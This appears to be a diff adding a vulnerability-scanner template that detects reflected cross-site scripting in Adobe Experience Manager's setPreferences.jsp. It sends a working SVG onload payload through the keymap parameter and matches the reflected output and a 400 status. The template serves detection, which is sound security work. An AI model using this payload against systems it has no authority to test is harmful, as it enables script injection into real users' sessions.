@@ -1,0 +1,25 @@
+id: aem-setpreferences-xss
+info:
+  name: Adobe Experience Manager - Cross-Site Scripting
+  severity: high
+  tags:
+  - aem
+  - xss
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/crx/de/setPreferences.jsp;%0A.html?language=en&keymap=<svg/onload=confirm(document.domain);>//a'
+  - '{{BaseURL}}/content/crx/de/setPreferences.jsp;%0A.html?language=en&keymap=<svg/onload=confirm(document.domain);>//a'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <svg/onload=confirm(document.domain);>
+    - A JSONObject text must begin with
+  - type: status
+    status:
+    - 400
